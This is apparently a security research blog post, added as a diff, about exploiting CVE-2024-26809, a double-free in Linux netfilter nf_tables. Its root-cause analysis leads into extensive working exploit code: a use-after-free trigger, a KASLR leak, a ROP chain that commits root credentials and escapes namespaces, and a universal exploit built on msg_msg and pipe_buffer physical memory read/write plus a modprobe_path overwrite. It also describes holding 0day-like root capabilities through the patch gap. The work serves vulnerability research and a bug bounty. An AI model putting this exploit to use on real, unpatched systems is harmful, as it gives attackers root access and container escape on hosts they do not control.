@@ -1,0 +1,321 @@
+# OtterRoot: Netfilter universal root 1-day
+
+![Pedro Pinto](https://osec.io/_astro/avatar.DcCZAZd4_Z1OIXFu.webp) [Pedro Pinto](https://osec.io/authors/pedro/) Nov 25, 2024 [#linux](https://osec.io/tags/linux/)[#exploitation](https://osec.io/tags/exploitation/)
+
+A peek into the state of Linux kernel security and the open-source patch-gap. We explore how we monitored commits to find new bug fixes and achieved 0day-like capabilities by exploiting a 1-day vulnerability.
+
+[![OtterRoot: Netfilter universal root 1-day](https://osec.io/_astro/banner.B3vxJLDA_ZJGkDy.webp)](#)
+
+In late March, I attempted to monitor commits in Linux kernel subsystems that are hotspots for exploitable bugs, partially as an experiment to study how feasible it is to maintain LPE/container escape capabilities by patch-gapping/cycling 1-days, but also to submit to the [KernelCTF VRP](https://google.github.io/security-research/kernelctf/rules.html).
+
+During the research, I quickly came across an exploitable bug fixed in netfilter, which was labeled CVE-2024-26809 (originally discovered by [lonial con](https://github.com/conlonialC)) and was able to exploit it in the KernelCTF LTS instance and write a universal exploit that runs across different kernel builds without the need to recompile with different symbols or ROP gadgets.
+
+In this post, I’ll discuss how I exploited a 1day to obtain 0day-like LPE/container escape capabilities for around two months by quickly abusing the patch-gap to write an exploit before the fix could go downstream. I’ll also share my journey analyzing the patch to understand the bug, isolate the commit(s) that introduced it, exploit it in the KernelCTF VRP, and, finally, how I developed a universal exploit to target mainstream distros.
+
+## The kernel
+
+The kernel lies at the very core of an OS; its purpose is not to be a regular application but to create a platform that applications can run on top of. The kernel touches hardware directly to implement everything you can expect from your OS, such as user isolation and permissions, networking, filesystem access, memory management, task scheduling, etc.
+
+[![The kernel sits between applications and the CPU, memory, and devices](https://osec.io/_astro/kernal.DVldae3p_Z1RmD1T.webp)](#)
+
+The kernel exposes an interface that user applications can use to request things they can’t do directly (e.g. map some memory to my process’ virtual address space, expose some file to my process, open a network socket, etc.). This is called the syscall interface, the main form of passing data from userspace to kernelspace.
+
+### Kernel exploitation
+
+As the kernel processes requests passed by user applications, it is subject to bugs and security vulnerabilities just as any code would, ranging from logic issues to memory corruptions that attackers can use to hijack the execution in kernel context or escalate privileges in some other way. With that in mind, we can expect the typical kernel exploit to look like this:
+
+- Trigger some memory corruption in some kernel subsystem
+- Use it to acquire some stronger primitive (Control-flow, Arb R/W, etc.)
+- Use your current primitive to escalate your privileges (usually by changing the creds of your process or something with similar consequences)
+
+I strongly recommend reading Lkmidas’ Intro to Kernel Exploitation [blog post](https://lkmidas.github.io/posts/20210123-linux-kernel-pwn-part-1/) to become more familiar with the topic.
+
+## `nf_tables`
+
+`nf_tables` is a component of the netfilter subsystem of the Linux kernel. It is a package filtering mechanism, and it’s the current backend used by tools like iptables and Firewalld. Its internals have been thoroughly discussed by other researchers [1](https://pwning.tech/nftables), [2](https://starlabs.sg/blog/2023/09-nftables-adventures-bug-hunting-and-n-day-exploitation). I recommend reading those briefly to understand the hierarchical structure of `nf_table` objects and how we can manipulate them to create configurable filtering mechanisms.
+
+For the sake of this blog post I’ll omit any details that are not directly related to the vulnerability.
+
+### Transactions
+
+A transaction is an interaction that updates `nf_tables` objects/state. It’s roughly composed of a batch of operations that modify some `nf_tables` object (adding/removing/editing tables, sets, elements, objects, etc). They are roughly composed of 3 different passes:
+
+- **Control plane** Prepare each operation, and if some fail, abort the whole batch; otherwise, commit the entire batch.
+- **Commit path** After the control plane, if all succeed, we apply the changes (effectively modify tables, sets, etc.).
+- **Abort path** Only triggered when some error condition is detected in the control plane; undo actions done during the control plane and skip commitment.
+
+## Vulnerability details
+
+Moving on, let’s check out the [patch](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=b0e256f3dd2ba6532f37c5c22e07cb07a36031ee) that fixed the bug:
+
+``` diff
+1diff --git a/net/netfilter/nft_set_pipapo.c b/net/netfilter/nft_set_pipapo.c2index c0ceea068936a6..df8de509024637 1006443--- a/net/netfilter/nft_set_pipapo.c4+++ b/net/netfilter/nft_set_pipapo.c5@@ -2329,8 +2329,6 @@ static void nft_pipapo_destroy(const struct nft_ctx *ctx,6
+7        m = rcu_dereference_protected(priv->match, true);8
+9  if (m) {10   rcu_barrier();11
+12-  nft_set_pipapo_match_destroy(ctx, set, m);13-14   for_each_possible_cpu(cpu)15    pipapo_free_scratch(m, cpu);16   free_percpu(m->scratch);17@@ -2342,8 +2340,7 @@ static void nft_pipapo_destroy(const struct nft_ctx *ctx,18  if (priv->clone) {19   m = priv->clone;20
+21-  if (priv->dirty)22-   nft_set_pipapo_match_destroy(ctx, set, m);23+  nft_set_pipapo_match_destroy(ctx, set, m);24
+25   for_each_possible_cpu(cpu)26    pipapo_free_scratch(priv->clone, cpu);
+```
+
+If the `priv->dirty` and `priv->clone` variables are set, `nft_set_pipapo_match_destroy()` is called twice, once with `priv->match` as an argument, and then again with `priv->clone`. Looking at what this function does, we can see that it is iterating over the `setelem`s of the `set` and calling `nf_tables_set_elem_destroy()` for each of them:
+
+``` c
+1static void nft_set_pipapo_match_destroy(const struct nft_ctx *ctx,2      const struct nft_set *set,3      struct nft_pipapo_match *m)4{5 struct nft_pipapo_field *f;6 int i, r;7
+8 for (i = 0, f = m->f; i < m->field_count - 1; i++, f++)9  ;10
+11 for (r = 0; r < f->rules; r++) {12  struct nft_pipapo_elem *e;13
+14  if (r < f->rules - 1 && f->mt[r + 1].e == f->mt[r].e)15   continue;16
+17  e = f->mt[r].e;18
+19  nf_tables_set_elem_destroy(ctx, set, &e->priv);20 }21}
+```
+
+Which will then `kfree()` the `setelem`.
+
+``` c
+1void nf_tables_set_elem_destroy(const struct nft_ctx *ctx,2    const struct nft_set *set,3    const struct nft_elem_priv *elem_priv)4{5 struct nft_set_ext *ext = nft_set_elem_ext(set, elem_priv);6
+7 if (nft_set_ext_exists(ext, NFT_SET_EXT_EXPRESSIONS))8  nft_set_elem_expr_destroy(ctx, nft_set_ext_expr(ext));9
+10 kfree(elem_priv);11}
+```
+
+The `nft_pipapo_match` objects contain views of the `setelem`’s of a `set`. The difference between the `priv->match` and `priv->clone` match objects is that the clone has a view of not only already committed `setelem`’s that the “normal” one has but also a view of the `setelem`’s that was still not committed that only exists in the current control-plane. In other words, the control plane makes changes to the clone, and if the commit path is reached, the changes are committed to `priv->match`.
+
+### Root-cause analysis
+
+So `nf_tables_set_elem_destroy` being called for both match objects seems like a pretty straightforward double-free of the `setelem`s that had already been committed since those will have duplicated views. At first glance, this is some bizarre-looking code. How did this bug come to be? How was it not detected before? Let’s try to get to the bottom of it.
+
+We should now try to understand how to reach that path with the `priv->dirty` flag set, which is a member of the private data of a pipapo `setelem` that becomes true whenever a change is made to the `set` during the control-plane pass of a transaction. This is to tell the commit path that this `set` has changes that have to be committed. If we refer to the code, we see that we can make the `set` dirty by inserting a new element.
+
+``` c
+1static int nft_pipapo_insert(const struct net *net, const struct nft_set *set,2        const struct nft_set_elem *elem,3        struct nft_elem_priv **elem_priv)4{5[...]6 priv->dirty = true;7[...]8}
+```
+
+We also see that when the changes are commited, this flag is then unset.
+
+``` c
+1static void nft_pipapo_commit(struct nft_set *set)2{3[...]4 if (!priv->dirty)5  return;6[...]7 priv->dirty = false;8[...]9}
+```
+
+We can conclude that as long as we can, in the same transaction, insert a `setelem` in the `set` to make it dirty and then delete the `set`, we will be able to trigger the double-free. But there is another condition: in the commit path, if a `set`’s `->commit()` method is executed before its `->destroy()` method, then the `dirty` flag will be unset, and we won’t be able to trigger the double-free.
+
+Let’s once again refer to the code and see how these methods are called.
+
+``` c
+1static int nf_tables_commit(struct net *net, struct sk_buff *skb)2{3[...]4  case NFT_MSG_DELSET:5  case NFT_MSG_DESTROYSET: // [1]6   nft_trans_set(trans)->dead = 1; // [2]7   list_del_rcu(&nft_trans_set(trans)->list);8   nf_tables_set_notify(&trans->ctx, nft_trans_set(trans),9          trans->msg_type, GFP_KERNEL);10   break;11  case NFT_MSG_NEWSETELEM: // [3]12[...]13   if (te->set->ops->commit &&14       list_empty(&te->set->pending_update)) {15    list_add_tail(&te->set->pending_update,16           &set_update_list);17   }18[...]19 }20
+21 nft_set_commit_update(&set_update_list);22[...]23 nf_tables_commit_release(net);24
+25 return 0;26}
+```
+
+The `nft_set_commit_update()` function in the code above will call the `->commit()` method for any objects that were marked as pending an update.
+
+``` c
+1static void nft_set_commit_update(struct list_head *set_update_list)2{3 struct nft_set *set, *next;4
+5 list_for_each_entry_safe(set, next, set_update_list, pending_update) {6  list_del_init(&set->pending_update);7
+8  if (!set->ops->commit || set->dead) // [4]9   continue;10
+11  set->ops->commit(set); // [5]12 }13}
+```
+
+Later on, the `nf_tables_commit_release()` function is called to free any objects that were marked for release, and eventually calls the `set`’s `->destroy()` method:
+
+``` c
+1static void nf_tables_commit_release(struct net *net)2{3[...]4 schedule_work(&trans_destroy_work);5[...]6}7[...]8static void nf_tables_trans_destroy_work(struct work_struct *w)9{10[...]11 list_for_each_entry_safe(trans, next, &head, list) {12  nft_trans_list_del(trans);13  nft_commit_release(trans);14 }15}16[...]17static void nft_commit_release(struct nft_trans *trans)18{19 switch (trans->msg_type) {20[...]21 case NFT_MSG_DELSET:22 case NFT_MSG_DESTROYSET:23  nft_set_destroy(&trans->ctx, nft_trans_set(trans));24[...]25}26[...]27static void nft_set_destroy(const struct nft_ctx *ctx, struct nft_set *set)28{29[...]30 set->ops->destroy(ctx, set);31[...]32}
+```
+
+It may appear as if it would be impossible to make `priv->dirty` true in the release step because the `->commit()` method is always invoked first… However, one last piece brings this bug to life: the `set->dead` flag. If a `set` was marked for deletion, it receives the `set->dead` flag [2]. If this flag is set, then the commit path will skip any commitments to this `set` [4]. This is extremely convenient for us and will allow us to trigger the double-free because the `priv ->dirty` flag is not cleared when it should have been.
+
+## Tracing the guilty commit
+
+The above scenario raises some interesting suppositions about how this vulnerability was introduced. See, any [advisories](https://ubuntu.com/security/CVE-2024-26809) about this vulnerability will say it was introduced by this [commit](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=9827a0e6e23bf43003cd3d5b7fb11baf59a35e1e), which sounds fair considering this added the weird code that frees twice in the same path. However, by checking the blame on the `set->dead` flag, which was what actually made this exploitable, we will learn that it was only introduced over a year after the commit above in this [commit](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=5f68718b34a531a556f2f50300ead2862278da26).
+
+By reading the message of the first commit, we can finally understand why this code was added:
+
+``` txt
+1New elements that reside in the clone are not released in case that the2transaction is aborted.3
+4[16302.231754] ------------[ cut here ]------------5[16302.231756] WARNING: CPU: 0 PID: 100509 at net/netfilter/nf_tables_api.c:1864 nf_tables_chain_destroy+0x26/0x127 [nf_tables]6[...]7[16302.231882] CPU: 0 PID: 100509 Comm: nft Tainted: G        W         5.19.0-rc3+ #1558[...]9[16302.231887] RIP: 0010:nf_tables_chain_destroy+0x26/0x127 [nf_tables]10[16302.231899] Code: f3 fe ff ff 41 55 41 54 55 53 48 8b 6f 10 48 89 fb 48 c7 c7 82 96 d9 a0 8b 55 50 48 8b 75 58 e8 de f5 92 e0 83 7d 50 00 74 09 <0f> 0b 5b 5d 41 5c 41 5d c3 4c 8b 65 00 48 8b 7d 08 49 39 fc 74 0511[...]12[16302.231917] Call Trace:13[16302.231919]  <TASK>14[16302.231921]  __nf_tables_abort.cold+0x23/0x28 [nf_tables]15[16302.231934]  nf_tables_abort+0x30/0x50 [nf_tables]16[16302.231946]  nfnetlink_rcv_batch+0x41a/0x840 [nfnetlink]17[16302.231952]  ? __nla_validate_parse+0x48/0x19018[16302.231959]  nfnetlink_rcv+0x110/0x129 [nfnetlink]19[16302.231963]  netlink_unicast+0x211/0x34020[16302.231969]  netlink_sendmsg+0x21e/0x46021
+22Add nft_set_pipapo_match_destroy() helper function to release the23elements in the lookup tables.24
+25Stefano Brivio says: "We additionally look for elements pointers in the26cloned matching data if priv->dirty is set, because that means that27cloned data might point to additional elements we did not commit to the28working copy yet (such as the abort path case, but perhaps not limited29to it)."30
+31Fixes: 3c4287f62044 ("nf_tables: Add set type for arbitrary concatenation of ranges")32Reviewed-by: Stefano Brivio <sbrivio@redhat.com>33Signed-off-by: Pablo Neira Ayuso <pablo@netfilter.org>
+```
+
+As we previously discussed, committing changes to a pipapo `set` is implemented by creating a clone of the match object, to which changes are made during the control plane. Later, if we enter the commit path, the changes are committed in the `->commit()` method by simply replacing the `set`s match object with its updated clone. So checking the `priv->dirty` flag and then calling free again ensures we also free uncommitted changes.
+
+This doesn’t make sense in the commit path but only in the abort path. Evidently, when aborting the transaction that creates the `set`, there will be no committed changes, and there will only be the elements inside the clone, which will end up never being committed. So, to make sure we free these uncommitted elements, it’s crucial to free what’s in the clone.
+
+When this code was introduced, it was only reachable from the abort path because it was the only path where `set->ops->destroy()` could be called without clearing the `priv->dirty` flag, which was fine considering you didn’t have duplicated views of the `setelem`s, so they would all be in the clone set.
+
+But when the `set->dead` flag was introduced, some assumptions about the commit path were changed. It created a new way of reaching this code while having already committed changes in the set. This means any already committed changes will have a view in the “normal” match object and one in the clone.
+
+The vulnerability was fixed by only deleting elements from the clone because the clone should have all views of committed and uncommitted changes, effectively eliminating the double-free vulnerability.
+
+## KernelCTF exploit
+
+Now that we know the full story of the bug, let’s look into how I exploited it in the KernelCTF LTS instance before getting into the universal exploit. A great deal of the exploit is based on the `nft_object + udata` technique shared by lonial con in a [previous kernelCTF exploit](https://github.com/google/security-research/blob/master/pocs/linux/kernelctf/CVE-2023-4004_lts_cos_mitigation/docs/exploit.md).
+
+### Trigger UAF/avoid double-free detection
+
+The SLUB allocator has a naive double-free detection mechanism to spot straightforward sequences, such as the same object being added to the free-list twice in a row without any other objects being added in between. As we have seen, `nft_set_pipapo_match_destroy` iterates over the `setelems` in the set and frees each of them, so it should be relatively simple to avoid detection by having more than one element in the set, in which case the following will happen:
+
+1.  Element A gets freed
+2.  Element B gets free
+3.  Element A gets freed again (double-free)
+4.  Element B gets freed again (double-free)
+
+``` cpp
+1[...]2static void trigger_uaf(struct mnl_socket *nl, size_t size, int *msgqids)3{4[...]5    // TRANSACTION 26[...]7
+8    // create pipapo set9    uint8_t desc[2] = {16, 16};10    set = create_set(11        batch, seq++, exploit_table_name, "pwn_set", 0x1337,12        NFT_SET_INTERVAL | NFT_SET_OBJECT | NFT_SET_CONCAT, KEY_LEN, 2, &desc, NULL, 0, NFT_OBJECT_CT_EXPECT);13
+14    // commit 2 elems to set (elems A and B that will be double-freed)15    for (int i = 0; i < 2; i++)16    {17        elem[i] = nftnl_set_elem_alloc();18        memset(key, 0x41 + i, KEY_LEN);19        nftnl_set_elem_set(elem[i], NFTNL_SET_ELEM_OBJREF, "pwnobj", 7);20        nftnl_set_elem_set(elem[i], NFTNL_SET_ELEM_KEY, &key, KEY_LEN);21        nftnl_set_elem_set(elem[i], NFTNL_SET_ELEM_USERDATA, &udata_buf, size);22        nftnl_set_elem_add(set, elem[i]);23    }24[...]25
+26    // TRANSACTION 327[...]28    set = nftnl_set_alloc();29    nftnl_set_set_u32(set, NFTNL_SET_FAMILY, family);30    nftnl_set_set_str(set, NFTNL_SET_TABLE, exploit_table_name);31    nftnl_set_set_str(set, NFTNL_SET_NAME, "pwn_set");32
+33    // make priv->dirty true34    memset(key, 0xff, KEY_LEN);35    elem[3] = nftnl_set_elem_alloc();36    nftnl_set_elem_set(elem[3], NFTNL_SET_ELEM_OBJREF, "pwnobj", 7);37    nftnl_set_elem_set(elem[3], NFTNL_SET_ELEM_KEY, &key, KEY_LEN);38    nftnl_set_elem_add(set, elem[3]);39[...]40
+41    // double-free commited elems42[...]43    nftnl_set_free(set);44}45[...]
+```
+
+### Leaking KASLR
+
+Tables contain an outline user data buffer `udata` that we can both read and write. By allocating a `udata` buffer on the double-free slot and then overlapping it with an `nft_object` we can leak the `->ops` pointer, and use it to calculate the KASLR slide. [![Overlapping a table udata buffer with an nft_object so reading udata leaks the object and its ops pointer](https://osec.io/_astro/kaslr.D0EttQNV_2gVzrd.webp)](#)
+
+``` cpp
+1[...]2    // spray 3 udata buffers to consume elems A, B and A again3    udata_spray(nl, 0xe8, 0, 3, NULL);4
+5    // check if overlap happened (i.e if we have to overlapping udata buffers)6    char spray_name[16];7    char *udata[3];8    for (int i = 0; i < 3; i++)9    {10        snprintf(spray_name, sizeof(spray_name), "spray-%i", i);11        udata[i] = getudata(nl, spray_name);12    }13    if (udata[0][0] == udata[2][0])14    {15        puts("[+] got duplicated table");16    }17
+18    // Replace one of the udata buffers with nft_object19    // and read it's counterpart to leak the nft_object struct20    puts("[*] Info leak");21    deludata_spray(nl, 0, 1);22    wait_destroyer();23    obj_spray(nl, 0, 1, NULL, 0);24    uint64_t *fake_obj = (uint64_t *)getudata(nl, "spray-2");25[...]
+```
+
+### Leaking self pointer of `nft_object`
+
+As I’ll discuss in more depth in the ROP section, the exploit relies on a known address of controllable memory to work. I decided to use the `nft_object` to get its own address. This is possible because the `nft_object` has a `udata` pointer (similar to `table->udata` that I used for leaking KASLR), that I can use to read/write data.
+
+The `nft_object` struct also contains a `list_head` inserted in a circular list containing all `nft_object`’s that belong to a given `table`. Considering that our object is currently alone in its table, the `table->list.next` pointer in the `nft_object` will point back to the `list_head` contained in the `table` and vice-versa. [![Pointing the nft_object udata at table B so reading it returns the list pointer to the nft_object itself](https://osec.io/_astro/nft-object.DROXoOy0_Z2uxqmw.webp)](#)
+
+In short, that means that if we swap the `udata` pointer of the `nft_object` with its own `list.next` pointer we should be able to read a pointer back to the `nft_object`’s `list_head` which is also the start of the `nft_object` itself. **NOTE:** This is a novel small trick.
+
+``` cpp
+1[...]2    // Leak nft_object ptr using table linked list3    fake_obj[8] = 8;           // ulen = 84    fake_obj[9] = fake_obj[0]; // udata = list->next5    deludata_spray(nl, 2, 1);6    wait_destroyer();7    udata_spray(nl, 0xe8, 3, 1, fake_obj);8
+9    get_obj(nl, "spray-0", true);10    printf("[*] nft_object ptr: 0x%lx\n", obj_ptr);11[...]
+```
+
+### Hijacking control-flow
+
+To hijack control-flow, we can use `nft_object` once again. The `nft_object` struct has an `ops` pointer to a function pointer table. We can swap the `ops` pointer with the `udata` pointer, taking control of the pointer table. [![Overwriting the nft_object ops pointer with the udata pointer to a buffer holding a fake function table](https://osec.io/_astro/control-flow.B08I_SZ__iO1VF.webp)](#)
+
+``` cpp
+1[...]2    // Fake ops3    uint64_t *rop = calloc(29, sizeof(uint64_t));4    rop[0] = kaslr_slide + 0xffffffff81988647; // push rsi; jmp qword ptr [rsi + 0x39];5    rop[2] = kaslr_slide + NFT_CT_EXPECT_OBJ_TYPE;6[...]7    // Send ROP in object udata8    del_obj(nl, "spray-0");9    wait_destroyer();10    obj_spray(nl, 1, 1, rop, 0xb8);11    fake_obj = (uint64_t *)getudata(nl, "spray-3");12    DumpHex(fake_obj, 0xe8);13    uint64_t rop_addr = fake_obj[9]; // udata ptr14    printf("[*] ROP addr: 0x%lx\n", rop_addr);15
+16    // Point to fake ops17    fake_obj[16] = rop_addr - 0x20; // Point ops to fake ptr table18[...]19    // Write ROP20    puts("[*] Write ROP");21    deludata_spray(nl, 3, 1);22    wait_destroyer();23    udata_spray(nl, 0xe8, 4, 1, fake_obj);24
+25    // Takeover RIP26    puts("[*] Takeover RIP");27    dump_obj(nl, "spray-1");28[...]
+```
+
+### Bypass context switch in RCU critical-section
+
+The `nft_object` operations are invoked from an RCU critical-section, which can be a problem for ROPing since we want to switch contexts to userland after executing our payload, which is illegal in RCU critical-sections.
+
+A workaround has been discussed before by D3v17 in a [previous kernelCTF submission](https://github.com/google/security-research/blob/master/pocs/linux/kernelctf/CVE-2023-0461_mitigation/docs/exploit.md#post-rip) that basically consists in using memory write gadgets to overwrite the RCU lock in our `task_struct` before switching to userland. Although this works, I struggled to find useful gadgets but ended up coming up with an easier solution. There are kernel APIs specifically meant for acquiring/releasing the RCU lock, so we should be able to simply call `__rcu_read_unlock()` function and exit the RCU critical-section before switching contexts.
+
+``` cpp
+1    // ROP stage 12    int pos = 3;3
+4    rop[pos++] = kaslr_slide + __RCU_READ_UNLOCK;
+```
+
+### ROP
+
+Most of the ROP chain to escape the container as root is business as usual:
+
+- `commit_creds(&init_cred);` Commit root credentials to our process
+- `task = find_task_by_vpid(1);` Find the root process of our namespace
+- `switch_task_namespaces(task, &init_nsproxy);` Move it to the root namespace
+
+However, I had a hard time finding gadgets to easily move the return value of `find_task_by_vpid(1)` passed through `rax` to `rdi`. What I ended up going with was a `push rax; jmp qword ptr [rsi + 0x66]; ret` gadget, that allowed me to push the `rax` value onto the stack and then jump to a controlled location, where I stored a `pop rdi; ret` gadget to consume the new stack value and restore normal ROP execution. This very minor detour in the ROP flow looks like this:
+
+- We push the value onto the stack (stack pointer regresses)
+- We jump to our “trampoline” gadget (`pop rdi; ret;` location)
+- `pop rdi; ret` consumes the value from the stack (progressing the stack pointer back to where it should be), and then we bounce back to the next gadget
+
+``` cpp
+1[...]2    // commit_creds(&init_cred);3    rop[pos++] = kaslr_slide + 0xffffffff8112c7c0; // pop rdi; ret;4    rop[pos++] = kaslr_slide + INIT_CRED;5    rop[pos++] = kaslr_slide + COMMIT_CREDS;6
+7    // task = find_task_by_vpid(1);8    rop[pos++] = kaslr_slide + 0xffffffff8112c7c0; // pop rdi; ret;9    rop[pos++] = 1;10    rop[pos++] = kaslr_slide + FIND_TASK_BY_VPID;11    rop[pos++] = kaslr_slide + 0xffffffff8102e2a6; // pop rsi; ret;12    rop[pos++] = obj_ptr + 0xe0 - 0x66;            // rax -> rdi and resume rop13    rop[pos++] = kaslr_slide + 0xffffffff81caed31; // push rax; jmp qword ptr [rsi + 0x66];14
+15    // switch_task_namespaces(task, &init_nsproxy);16    rop[pos++] = kaslr_slide + 0xffffffff8102e2a6; // pop rsi; ret;17    rop[pos++] = kaslr_slide + INIT_NSPROXY;18    rop[pos++] = kaslr_slide + SWITCH_TASK_NAMESPACES;19[...]
+```
+
+### Grabbing the kernelCTF flag
+
+[![Terminal output of the exploit leaking KASLR, getting root, and printing the kernelCTF flag](https://osec.io/_astro/flag.BRESWXFW_Z1bhuDd.webp)](#) You can find the kernelCTF exploit in our [GitHub](https://github.com/otter-sec/OtterRoot/blob/master/kernelctf/exploit.c).
+
+## Universal exploit
+
+After exploiting KernelCTF, I decided to use this vulnerability to craft a universal exploit (one that works stably regardless of the target without needing to be modified). I took a different approach to avoid some compatibility and reliability pitfalls, the biggest ones being ROP and anything else that relies on kernel data offsets because those change from build to build. It’s not uncommon to compile a list of gadgets for the different builds but it makes more sense just to avoid the trouble entirely.
+
+### Pivot capability using msg_msg->mlist.next pointer
+
+Using the double-free vulnerability we can overlap a `msg_msg` object with with `udata` and control the `m_list.next` pointer.
+
+``` cpp
+1/* one msg_msg structure for each message */2struct msg_msg {3 struct list_head m_list;4 long m_type;5 size_t m_ts;  /* message text size */6 struct msg_msgseg *next;7 void *security;8 /* the actual message follows immediately */9};10[...]11struct list_head {12 struct list_head *next, *prev;13};
+```
+
+This is particularly interesting if we send messages of different sizes on the same queue, making the `mlist.next` pointer of a message that lives in one cache point into a different cache. So, by spraying `msg_msg` in kmalloc-cg-256 with a secondary message in each queue living in kmalloc-cg-1k.
+
+By incrementing the next pointer of our controllable `msg_msg` by 256, we are able to make it point to the different secondary message that is already referenced by a different primary message, creating a duplicated reference. We allow an easy way of pivoting our double-free capabilities to other caches and attacking a greater variety of objects. [![Duplicating a msg_msg reference across mqueues, then overlapping skbuf data with a pipe_buffer in kmalloc-cg-1k](https://osec.io/_astro/msg-msg.BdDkl3uS_wocJ9.webp)](#)
+
+``` cpp
+1[...]2    // Spray msg_msg in kmalloc-256 and kmalloc-1k3    msg_t *msg = calloc(1, sizeof(msg_t) + 0xe8 - 48);4    int qid[SPRAY];5    for (int i = 0; i < SPRAY; i++)6    {7        qid[i] = msgget(IPC_PRIVATE, 0666 | IPC_CREAT);8        if (qid[i] < 0)9        {10            perror("[-] msgget");11        }12        *(uint32_t *)msg->mtext = i;13        *(uint64_t *)&msg->mtext[8] = 0xdeadbeefcafebabe;14        msg->mtype = MTYPE_PRIMARY;15        msgsnd(qid[i], msg, 0xe8 - 48, 0);16        msg->mtype = MTYPE_SECONDARY;17        msgsnd(qid[i], msg, 1024 - 48, 0);18    }19    // Prepare evil msg20    int evilqid = msgget(IPC_PRIVATE, 0666 | IPC_CREAT);21    if (evilqid < 0)22    {23        perror("[-] msgget");24    }25[...] // trigger double-free in kmalloc-256
+```
+
+### Using pipe_buffer->page pointer for physical read/write
+
+Now that we have increased the reach of our double-free, it’s probably a good idea to go to `kmalloc-1k` and `overlap pipe_buffer` with `skbuf` data to control the `page` field.
+
+The `page` field is a pointer into `vmemmap_base`, which contains all page structs used to track memory mapped to the kernel. This pointer is used to fetch the address of the data associated with a given pipe when reading/writing. [![A pipe_buffer page pointer redirected to a different page struct in vmemmap](https://osec.io/_astro/pipe-buffer.C1_iMb22_1pLXBQ.webp)](#)
+
+This now allows us to navigate the `vmemmap_base` array and use our pipe as an interface to read/write kernel memory directly.
+
+### Bruteforce physical kernel base
+
+With the capability to iterate over kernel memory pages and read/write them, we could easily look for any value we want to overwrite, such as `modprobe_path`. Keep in mind that simply searching page by page from the start of `vmemmap_base` can be very time-consuming because the physical address at which the kernel base is loaded is randomized. However, the start of the kernel base is always aligned by a constant `PHYSICAL_ALIGN` value, 0x200000 by default in amd64, so we can significantly speed up our search by first only looking at aligned addresses for something that looks like the kernel base and then start a page by page search from there.
+
+``` cpp
+1[...]2// Bruteforce phys-KASLR3    uint64_t kernel_base;4    bool found = false;5    uint8_t data[PAGE_SIZE] = {0};6    puts("[*] bruteforce phys-KASLR");7    for (uint64_t i = 0;; i++)8    {9        kernel_base = 0x40 * ((PHYSICAL_ALIGN * i) >> PAGE_SHIFT);10        pipebuf->page = vmemmap_base + kernel_base;11        pipebuf->offset = 0;12        pipebuf->len = PAGE_SIZE + 1;13[...]14        for (int j = 0; j < PIPE_SPRAY; j++)15        {16            memset(&data, 0, PAGE_SIZE);17            int count;18            if (count = read(pfd[j][0], &data, PAGE_SIZE) < 0)19            {20                continue;21            }22[...]23
+24            if (is_kernel_base(data)) // [1] identify kernel base25            {26                found = true;27                break;28            }29        }30
+31[...]
+```
+
+Notice that at [1] we call the `is_kernel_base()` function. This is a function based on lau’s exploit [5] that basically matches for multiple byte patterns that may exist at the kernel base page across different builds, to maximize compatibility.
+
+``` cpp
+1[...]2static bool is_kernel_base(unsigned char *addr)3{4    // thanks lau :)5
+6    // get-sig kernel_runtime_17    if (memcmp(addr + 0x0, "\x48\x8d\x25\x51\x3f", 5) == 0 &&8        memcmp(addr + 0x7, "\x48\x8d\x3d\xf2\xff\xff\xff", 7) == 0)9        return true;10
+11    // get-sig kernel_runtime_212    if (memcmp(addr + 0x0, "\xfc\x0f\x01\x15", 4) == 0 &&13        memcmp(addr + 0x8, "\xb8\x10\x00\x00\x00\x8e\xd8\x8e\xc0\x8e\xd0\xbf", 12) == 0 &&14        memcmp(addr + 0x18, "\x89\xde\x8b\x0d", 4) == 0 &&15        memcmp(addr + 0x20, "\xc1\xe9\x02\xf3\xa5\xbc", 6) == 0 &&16        memcmp(addr + 0x2a, "\x0f\x20\xe0\x83\xc8\x20\x0f\x22\xe0\xb9\x80\x00\x00\xc0\x0f\x32\x0f\xba\xe8\x08\x0f\x30\xb8\x00", 24) == 0 &&17        memcmp(addr + 0x45, "\x0f\x22\xd8\xb8\x01\x00\x00\x80\x0f\x22\xc0\xea\x57\x00\x00", 15) == 0 &&18        memcmp(addr + 0x55, "\x08\x00\xb9\x01\x01\x00\xc0\xb8", 8) == 0 &&19        memcmp(addr + 0x61, "\x31\xd2\x0f\x30\xe8", 5) == 0 &&20        memcmp(addr + 0x6a, "\x48\xc7\xc6", 3) == 0 &&21        memcmp(addr + 0x71, "\x48\xc7\xc0\x80\x00\x00", 6) == 0 &&22        memcmp(addr + 0x78, "\xff\xe0", 2) == 0)23        return true;24
+25    return false;26}27[...]
+```
+
+### Overwriting `modprobe_path`
+
+Finding the `/sbin/modprobe` string in kernel memory and replacing it with a controlled value that points to a file we own finally becomes relatively trivial.
+
+A very well-known trick for this to work, although we are running in a chroot without being able to create files at the root filesystem, is using a memfd exposed through `/proc/<pid>/fd/<n>.` It’s worth adding that, given that our pid outside the unprivileged namespace is unknown to us, we brute-force it.
+
+``` cpp
+1[...]2    puts("[*] overwrite modprobe_path");3    for (int i = 0; i < 4194304; i++)4    {5        pipebuf->page = modprobe_page;6        pipebuf->offset = modprobe_off;7        pipebuf->len = 0;8        for (int i = 0; i < SKBUF_SPRAY; i++)9        {10            if (write(sock[i][0], pipebuf, 1024 - 320) < 0)11            {12                perror("[-] write(socket)");13                break;14            }15        }16
+17        memset(&data, 0, PAGE_SIZE);18        snprintf(fd_path, sizeof(fd_path), "/proc/%i/fd/%i", i, modprobe_fd);19
+20        lseek(modprobe_fd, 0, SEEK_SET);21        dprintf(modprobe_fd, MODPROBE_SCRIPT, i, status_fd, i, stdin_fd, i, stdout_fd);22
+23        if (write(pfd[pipe_idx][1], fd_path, 32) < 0)24        {25            perror("\n[-] write(pipe)");26        }27
+28        if (check_modprobe(fd_path))29        {30            puts("[-] failed to overwrite modprobe");31            break;32        }33
+34        if (trigger_modprobe(status_fd))35        {36            puts("\n[+] got root");37            goto out;38        }39
+40        for (int i = 0; i < SKBUF_SPRAY; i++)41        {42            if (read(sock[i][1], leak, 1024 - 320) < 0)43            {44                perror("[-] read(socket)");45                return -1;46            }47        }48    }49    puts("[-] fake modprobe failed");50[...]
+```
+
+This trick has already been throughly detailed by [lau](https://pwning.tech/nftables/#28-overwriting-modprobepath), so we won’t go much more into it.
+
+### Universal exploit demo
+
